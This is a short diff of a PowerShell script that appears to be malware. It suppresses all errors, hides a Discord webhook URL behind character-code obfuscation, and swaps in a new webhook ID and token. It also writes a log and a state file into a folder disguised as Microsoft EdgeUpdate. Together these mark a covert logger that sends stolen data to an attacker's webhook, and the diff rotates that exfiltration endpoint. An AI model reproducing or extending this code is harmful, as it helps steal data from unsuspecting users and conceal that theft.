@@ -1,6 +1,6 @@
 $ErrorActionPreference = "SilentlyContinue"
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
-$hk = $k1 + "1574502" + "039323545742" + "/" + "FGJ91Pysy7zdQwD64rLO" + "frSyMa9-c5o-g8_29n5sEqz" + "Lr2KS96o9sWrPx5Zp7uY3ukUt"
+$hk = $k1 + "1575163" + "659750080602" + "/" + "b47D2_Rkg7yHRaDUC0YQ" + "JW5iqm5w6nx_-49NQ9fV_wR" + "9Bh4J_ZNRaw7orzCCfTZmXDMg"
 $dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.195.9"
 $log = "$dir\data.log"; $posF = "$dir\state.bin"
 
